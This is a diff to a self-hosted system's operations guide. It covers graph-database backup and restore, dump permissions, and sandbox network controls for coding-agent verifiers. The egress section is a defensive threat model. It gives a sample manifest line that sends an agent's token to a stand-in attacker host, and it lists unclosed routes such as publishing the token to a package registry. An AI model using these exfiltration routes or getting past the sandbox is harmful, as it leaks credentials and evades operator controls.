@@ -34,16 +34,66 @@ read-only into the sidecar (e.g. `minio_data:/minio-data:ro`). Without it, uploa
 originals (voice notes, images, documents) have no backup — only the memories
 extracted from them do.
 
+Each dump has a sibling `life_graph_<timestamp>.graph` manifest: the Apache AGE label
+inventory (`graph|label|kind|rows`) read from the **same snapshot** as the dump
+(`pg_dump --snapshot`), so a restore can be held to exact graph counts.
+
+`job_runs.status` for `backup`: `success` (dump, and the off-site copy when one is
+configured), `partial` (dump fine, off-site copy skipped or failed — `error` says why),
+`failed` (no dump). `backup_offsite` retries are `success` or `failed`. A failed backup,
+a failed drill, and an off-site copy that has not succeeded for `OFFSITE_ALERT_HOURS`
+(default 24) each write an owner notification (`notifications.source_type='backup'`,
+once per kind per UTC day; recipients `BACKUP_ALERT_TENANTS`, else the tenant with the
+most memories).
+
+### Restoring an Apache AGE graph (why `restore.sh` is not a plain `pg_restore`)
+
+AGE's catalog lives in two extension tables, `ag_catalog.ag_graph` and
+`ag_catalog.ag_label`, and `ag_label` has a foreign key onto `ag_graph`. pg_restore does
+not order data by foreign keys, so:
+
+- `pg_restore -j N` loads `ag_label` alongside `ag_graph`, the COPY fails
+  `fk_graph_oid`, and the graph returns with its vertex/edge tables but **zero labels**;
+  cypher on that database crashed the server process (signal 11).
+- `pg_restore --clean` into an existing database fails ("table X is for label X") and
+  appends every vertex a second time.
+
+`scripts/lib_backup.sh` (`restore_dump`) restores only into an empty database, in four
+steps: schema → `ag_graph` then `ag_label` rows (serial) → all other data → indexes and
+constraints (`RESTORE_JOBS` parallelism is safe for the last two). `restore.sh` restores
+into a staging database, verifies it, and only then renames the current database to
+`<name>_before_restore_<timestamp>` and the staging one into place. `ag_graph.graphid`
+keeps the source's OID while the restored schema gets a new one; AGE 1.5 works with
+that (MATCH, CREATE with existing and new labels were tested), so it is left as is.
+
 ### What the restore drill verifies
 
-1. Latest dump restores into a scratch database (`life_graph_verify`) on the same server.
-2. Row counts for `memories`, `sessions`, `capture_events`, `decisions`, `predictions`,
+1. Latest dump restores into a scratch database (`life_graph_verify`) on the same server,
+   using the procedure above. **Any** pg_restore error fails the drill.
+2. Graph: `ag_graph`/`ag_label` rows, rows per label, vertex and edge totals equal the
+   dump's manifest (older dumps without one: the live graph); every label table has a
+   catalog row; every label's id sequence is ahead of its data. Only then does cypher
+   run — a `MATCH` per label must return the manifest's count. (Cypher on a broken
+   catalog can crash the server, and the drill runs on the live server.)
+3. Row counts for `memories`, `sessions`, `capture_events`, `decisions`, `predictions`,
    `agent_tasks` — restored `memories` count must be ≥ 90% of live (`MIN_ROW_RATIO`).
    Each table is looked up in whichever schema holds it (`public` or `life_graph`);
    the drill log and `job_runs` result name tables schema-qualified.
-3. Embedding sample: restored DB must contain non-null embeddings with the right dimensions.
-4. Warns if the latest dump is older than 48h (nightly backup broken).
-5. Scratch database is dropped afterwards; outcome recorded in `job_runs`.
+4. Embedding sample: restored DB must contain non-null embeddings with the right dimensions.
+5. Warns if the latest dump is older than 48h (nightly backup broken).
+6. Scratch database is dropped afterwards; outcome recorded in `job_runs` (with the
+   graph numbers under `result.graph`); a failure also notifies the owner.
+
+### Who can read the dumps
+
+Dumps are plaintext: every memory, every message. The scripts run under `umask 077` and
+`chmod 600` their output, which works on a Linux filesystem (the `backup_data` volume).
+On a Windows drive mounted into WSL (DrvFs, e.g. `/mnt/h`) without the `metadata` mount
+option, chmod is silently ignored and every file shows `rwxrwxrwx`; what actually
+controls access there is the Windows ACL. Restrict the backup folder on the Windows side
+(remove `Authenticated Users` / `Users`, keep your account, `SYSTEM`, `Administrators`),
+or mount the drive with `metadata` (`/etc/wsl.conf` `[automount] options = "metadata"`).
+Encrypting local dumps is not implemented; the off-site copy is encrypted by restic.
 
 **Untested backups don't count.** A `restore_drill` failure means your backups may be garbage — treat it as a P0.
 
@@ -62,10 +112,14 @@ With `MINIO_DATA_DIR` set, restic backs up the raw MinIO directory (which dedupl
 between runs) and skips the local `minio_*.tar.gz`, which would re-upload in full nightly.
 
 The off-site step is **best-effort**: the local dump has already succeeded, so an
-unreachable repository is recorded in `job_runs` (`offsite: false`, `offsite_error`)
-instead of failing the job. `backup.sh` probes the repository first
-(`RESTIC_PROBE_TIMEOUT`, default 60s), because restic otherwise retries an offline
-backend for about 15 minutes. Check for a run of `offsite: false` in the weekly review.
+unreachable repository does not fail the backup — the run is recorded as
+`status='partial'` (`offsite: false`, `offsite_error`), a retry that still cannot upload
+as `failed`, and after `OFFSITE_ALERT_HOURS` without a good copy the owner is notified.
+(Before this, both were recorded as `success`, which hid a week of failed uploads.)
+`backup.sh` probes the repository first (`RESTIC_PROBE_TIMEOUT`, default 60s), because
+restic otherwise retries an offline backend for about 15 minutes. "Repository
+unreachable" with the host answering on Tailscale but the port refusing means the
+rest-server on the repository host is not running.
 
 | Variable | Purpose |
 |---|---|
@@ -243,7 +297,11 @@ stat -c '%a %n' ~/.config/life-graph/vault.key   # expect 600
 # 1. Provision the stack (postgres up, app down)
 docker compose -f docker-compose.production.yml up -d postgres
 
-# 2. Restore the latest dump (interactive confirmation)
+# 2. Restore the latest dump (interactive confirmation; --yes skips it). Restores into a
+#    staging database, verifies the graph against life_graph_<TIMESTAMP>.graph, then
+#    swaps it in and keeps the old database as life_graph_before_restore_<ts>.
+#    Never use plain `pg_restore --clean` or `pg_restore -j` (see "Restoring an Apache
+#    AGE graph" above).
 docker compose -f docker-compose.production.yml run --rm backup \
   bash /scripts/restore.sh /backups/life_graph_<TIMESTAMP>.dump
 
@@ -259,7 +317,7 @@ curl -fsS http://localhost/health
 
 ## Monitoring Checklist (weekly)
 
-- [ ] `job_runs` shows a `backup` success for every night this week
+- [ ] `job_runs` shows a `backup` success for every night this week (`partial` = off-site copy missing)
 - [ ] `job_runs` shows a `restore_drill` success for Sunday
 - [ ] Off-site repo (`restic snapshots`) grew this week
 - [ ] Backup volume disk usage under control (`ls -lh /backups`)
@@ -500,7 +558,7 @@ Where coding drivers run, and how to run them safely. Design and threat model:
 | `claude_code`, `=none` | host, as the API user | **denied** unless `DRIVER_ALLOW_HOST_SHELL=true` | allowlist (`drivers/host_exec.py`) |
 | `opencode` (**parked**: `DRIVER_OPENCODE_ENABLED=false`, reports unavailable) | host, as the API user | **denied** unless `DRIVER_OPENCODE_ALLOW_BASH=true` | allowlist |
 | `local` | in the API process | `run_command`: `TOOL_SHELL_MODE=allowlist` (read-only programs) | `shell_allowlist.child_env()` |
-| verifiers | `VERIFIER_SANDBOX=docker`: `--network none` container. `=none`: code-executing checks are **inconclusive** unless `VERIFIER_ALLOW_HOST_EXECUTION=true` | — | — |
+| verifiers | `VERIFIER_SANDBOX=docker`: checks in a `--network none` container; dependency setup on an internal network, egress only via the proxy to package registries (see "Verifier setup egress"). `=none`: code-executing checks are **inconclusive** unless `VERIFIER_ALLOW_HOST_EXECUTION=true` | — | — |
 
 ### Enable the task runtime
 
@@ -541,6 +599,71 @@ The agent's shell can run the project's tests offline (Python projects):
   `unavailable: …`). To turn it off, set `LIFE_GRAPH_DRIVER_RUNTIME_PROJECT_TOOLS=false`.
 - Node and JVM projects are not covered yet.
 
+### Verifier setup egress
+
+The verifier sandbox's setup phase (`sandbox.prepare_env` / `prepare_node_env` /
+`prepare_gradle_env`) installs dependencies from manifests the agent may have edited. Without a
+fence, `x @ https://evil.example/?t=<token>` in `requirements.txt` sends the agent's token out
+around the task runtime's allowlist. Two controls (`services/dev/setup_guard.py`):
+
+1. **Egress proxy (enforcing).** Each setup gets its own `--internal` network with an isolated
+   gateway (checked) and its own `life-graph-sandbox-egress` proxy, which relays only to the
+   toolchain's registries on 443. DNS for outside names does not resolve, and direct
+   connections have no route. The setup container has `HTTPS_PROXY` set (plus npm's
+   `npm_config_*proxy` and Java's `-Dhttps.proxyHost` for Gradle). Network, proxy and
+   container are removed after each setup. The startup and periodic sweep remove leftovers
+   labelled `life-graph.runtime.task=verifier-setup` once they are older than the setup
+   timeout plus 5 minutes.
+2. **Manifest scan (fail fast).** Before the cache lookup, setup is refused if any of these
+   names something other than a package from the registries: `requirements*.txt`,
+   `constraints*.txt`, `requirements/*.txt` (and their `-r`/`-c` includes),
+   `pyproject.toml` (and workspace members), `uv.toml`, `uv.lock`, `package.json`,
+   `package-lock.json`, `npm-shrinkwrap.json`, the Gradle build files and
+   `gradle-wrapper.properties`. Refused are direct URL, VCS, index or find-links overrides,
+   `--trusted-host`/`allow-insecure-host`, lockfile entries resolved from another host, and
+   local paths outside the worktree. Symlinked or unparseable manifests are refused too. A
+   refusal makes the verifier **inconclusive** (never passed). The message names the file and
+   host, never the query string.
+
+Hosts, by setting (comma-separated):
+
+```bash
+LIFE_GRAPH_VERIFIER_SETUP_EGRESS_PYTHON=pypi.org,files.pythonhosted.org
+LIFE_GRAPH_VERIFIER_SETUP_EGRESS_NODE=registry.npmjs.org
+LIFE_GRAPH_VERIFIER_SETUP_EGRESS_JVM=services.gradle.org,downloads.gradle.org,downloads.gradle-dn.com,plugins.gradle.org,plugins-artifacts.gradle.org,repo.maven.apache.org,repo1.maven.org,dl.google.com,maven.google.com
+```
+
+A project that really needs another host (a private index, a git dependency, a postinstall
+that downloads a binary) lists it in its registry setting `sandbox_setup_allow`: a list of
+hostnames, plus `path` to allow local paths outside the worktree. Those hosts are then allowed
+in the manifests **and** added to that project's setup proxy. An entry that is not a plain
+hostname refuses setup. This is operator configuration, like `sandbox_setup`. The worktree
+cannot change it.
+
+```bash
+curl -X PATCH .../kernel/projects/<id> -d '{"sandbox_setup_allow": ["pkgs.corp.example"]}'
+```
+
+Requirements: the egress image (`life-graph-sandbox-egress:dev`, or
+`LIFE_GRAPH_DRIVER_RUNTIME_EGRESS_IMAGE`) and docker >= 28 are now needed whenever
+`VERIFIER_SANDBOX=docker`. Without them, setup is unavailable and the checks that need it are
+inconclusive. There is no fallback to an open network or to the host. Cached environments are
+keyed as before. The scan runs before every cache lookup, so a cached env is never handed out
+for manifests that are now refused.
+
+What it does not close:
+
+- **Registries that accept writes on the same hostname.** `registry.npmjs.org` takes
+  `npm publish` and `plugins.gradle.org` takes plugin publishes. Code that runs during setup (an
+  npm lifecycle script, a Gradle build script, a dependency's own install script) could publish
+  a package that carries the token, using an account the attacker controls. PyPI uploads go to
+  `upload.pypi.org`, which is not allowed. Closing this needs a read-only mirror or a
+  pull-through cache (the proxy does not terminate TLS, so it cannot filter by method).
+- **The scan is a fast first check, not a parser for every format.** For example, a host-run
+  agent (OpenCode's `run_tests`) could rewrite a manifest between the scan and setup. The proxy
+  is what holds then.
+- The JVM path is covered by unit tests only. No JVM image was on the evidence machine.
+
 ### Claude login for sandboxed runs
 
 A sandboxed `claude_code` run (`task` or `docker`) in OAuth mode uses a **long-lived token**:
@@ -575,6 +698,30 @@ LIFE_GRAPH_DRIVER_CLAUDE_CODE_OAUTH_TOKEN=sk-ant-oat01-...
   `docker rm -f $(docker ps -aq --filter label=life-graph.runtime=1)`, plus `docker network
   prune --filter label=life-graph.runtime=1`. Never remove the shared `lg-rt-outbound`
   network while a task is running.
+
+### Runtime network addresses
+
+Each runtime's internal network gets an explicit `/28` from
+`LIFE_GRAPH_DRIVER_RUNTIME_SUBNET_POOL` (default `10.213.0.0/16`, prefix
+`LIFE_GRAPH_DRIVER_RUNTIME_SUBNET_PREFIX=28`, so 4096 networks). Docker's default address
+pools hold about 31 networks and the other stacks on this shared daemon use most of them: on
+2026-11-19 the 12th concurrent runtime failed with "all predefined address pools have been
+fully subnetted". The daemon config is not changed (that would restart every container).
+
+- The subnet is derived from the runtime id. If another network holds it, docker says
+  "Pool overlaps", and the runtime tries another one, 8 at most. After that the dispatch
+  fails closed (`sandbox_unavailable`). It never falls back to docker's default pools or to
+  the host. The rest of the network policy is unchanged: internal, isolated gateway, same
+  labels, same proxy. The chosen subnet is in the run's metadata (`runtime.subnet`).
+- The pool must be private IPv4 and must not overlap anything the host routes. On
+  2026-11-19, `10.213.0.0/16` was clear of WSL (`172.17.192.0/20`, `10.255.255.254`), every
+  docker network (`172.18-31/16`, `192.168.0-79/20`), Tailscale (`100.64.0.0/10`) and the
+  Windows LAN (`10.78.60.0/24`). Check again with `ip route` and `ipconfig` after joining a
+  new network (a VPN or another Wi-Fi), and move the pool if it now overlaps.
+- An empty pool means docker picks from its default pools (the old behaviour).
+- Evidence: `evals/reliability/20261119-runtime-pressure-subnet-pool.json` (23 runtimes, 20 at
+  once, all started) and `docs/security/runtime-probe-20261119-subnet-pool.json` (isolation
+  unchanged).
 
 ### Rollback
 
